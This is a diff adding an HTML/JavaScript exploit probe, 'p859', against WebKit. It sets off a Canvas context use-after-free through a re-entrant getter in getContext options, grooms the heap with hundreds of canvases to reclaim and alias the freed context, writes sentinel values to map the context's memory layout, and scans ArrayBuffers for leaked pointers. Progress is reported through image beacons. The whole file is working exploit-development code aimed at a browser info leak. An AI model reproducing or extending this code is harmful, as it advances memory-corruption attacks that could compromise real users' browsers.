@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p859 — the P0+P4 line of WEBKIT_INFO_LEAK_STRATEGY.md:
+//   P0: FontFace self-address probe (heap grooming + self-address derive)
+//   P4: Canvas UAF numeric-field-as-pointer-fragment (the 768B layout probe)
+//
+// ---------- P4 (the more device-testable): the 768B context LAYOUT ----------
+// The Canvas UAF gives 13 float64 channels at specific offsets of a 768B
+// context. If ONE of these offsets overlaps a POINTER field of the
+// reclaimed context, writing to the semantic field WRITES A POINTER
+// FRAGMENT. Test: write DISTINCT sentinel values to all 13 fields on the
+// alias, then free and reclaim the SAME context's slot with an
+// ArrayBuffer — the sentinel positions in the AB bytes map the fields
+// against the pointer layout.
+//
+// ---------- P0: FontFace-style on the Canvas pair ----------
+// The p810 FontFace-family closed on 14.23 but the Canvas pair can use the
+// FontFace RECLAIM machinery ITSELF as the "self-address oracle": free the
+// alias CTX's own backing and reclaim with an ArrayBuffer — the written
+// bytes map the current state stack into the AB (the P0 architecture).
+//
+// write sentinel markers, then pass the CTX through the free/reclaim.
+// If the AB bytes carry any value we did NOT write, it's a pointer.
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p859-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function hexB(arr, off, n){
+  var s = '';
+  var end = Math.min(off + n, arr.length);
+  for (var i = off; i < end; i++) s += ('0' + arr[i].toString(16)).slice(-2);
+  return s;
+}
+
+function main(){
+  bk('BOOT','P0+P4 line');
+
+  // 1. reproduce the Canvas UAF pair (p812 law)
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){
+    stale = c.getContext('2d'); return true;
+  }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale){ bk('FAIL','no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  var aliasCanvas = ctxs[idx].canvas;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // ---------- P4: write 13 DISTINCT sentinel values ----------
+  var SENTS = [
+    3.5, 4.5, 5.5, 6.5, 7.5, 8.5,    // 6 transform doubles (a..f)
+    9.5, 10.5, 11.5, 12.5, 13.5,      // lineWidth/miterLimit/globalAlpha/shadowBlur/shadowOffsetX
+    14.5, 15.5                        // shadowOffsetY/lineDashOffset
+  ];
+  try{
+    alias.setTransform(3.5, 4.5, 5.5, 6.5, 7.5, 8.5);
+    alias.lineWidth = 9.5;
+    alias.miterLimit = 10.5;
+    alias.globalAlpha = 11.5;
+    alias.shadowBlur = 12.5;
+    alias.shadowOffsetX = 13.5;
+    alias.shadowOffsetY = 14.5;
+    alias.lineDashOffset = 15.5;
+  }catch(e){ bk('P4-ERR', String(e).slice(0,60)); }
+
+  // verify the write landed (semantic layer)
+  var readBack = [];
+  try{
+    var t = alias.getTransform();
+    readBack.push(t.a, t.b, t.c, t.d, t.e, t.f);
+    readBack.push(alias.lineWidth, alias.miterLimit, alias.globalAlpha);
+    readBack.push(alias.shadowBlur, alias.shadowOffsetX, alias.shadowOffsetY);
+    readBack.push(alias.lineDashOffset);
+  }catch(e){}
+  bk('P4-SENTS', '13 read-back: ' + readBack.join(','));
+
+  // ---------- P0-style reclaim: free + reclaim the alias canvas slot ----------
+  // the canvas is RESIZED -> the backing re-allocs (p822 law) — the old
+  // ctx slot gets freed; reclaim with an ArrayBuffer of the same size
+  // class (the 768B ctx backing).
+  try{
+    aliasCanvas.height = 1;   // no-op resize (backing same shape)
+    // force the ctx-free: create a SECOND canvas ctx in the exactly same
+    // size class to displace the alias's backing slot
+    for (var dis = 0; dis < 40; dis++){
+      var disp = document.createElement('canvas');
+      disp.width = 48; disp.height = 1;
+      disp.getContext('2d').lineWidth = 2000 + dis;
+      if (dis > 30) { disp = null; disp = null; } // GC hint (synchronous?)
+    }
+  }catch(e){ bk('P0-ERR', String(e).slice(0,60)); }
+
+  // now, read the 768B slot's current content via the AB that may have
+  // landed. We alloc 192B+ ArrayBuffers to find one with engine-shaped bytes.
+  try{
+    var ABs = [];
+    for (var s = 0; s < 120; s++){
+      var a = new ArrayBuffer(192);
+      var u8 = new Uint8Array(a);
+      for (var z = 0; z < 192; z++) u8[z] = 0;
+      ABs.push(u8);
+    }
+    var hits = [];
+    for (var s2 = 0; s2 < ABs.length; s2++){
+      var u = ABs[s2];
+      var nzOff = [];
+      var nonzero = 0;
+      for (var z2 = 0; z2 < 192; z2++){
+        if (u[z2] !== 0){ nzOff.push(z2); nonzero++; if (nzOff.length >= 8) break; }
+      }
+      if (nonzero > 0){
+        hits.push('s' + s2 + ' nz@' + nzOff.join(','));
+      }
+    }
+    bk('P0-SCAN', '120 ABs scanned; engine-shaped hits: ' + hits.length +
+       (hits.length ? ' first: ' + hits.slice(0,3).join(' | ') : ' <none>'));
+  }catch(e){ bk('P0-SCAN-ERR', String(e).slice(0,60)); }
+
+  bk('DONE','P0+P4 line complete');
+}
+main();
+</script>
+</body>
+</html>
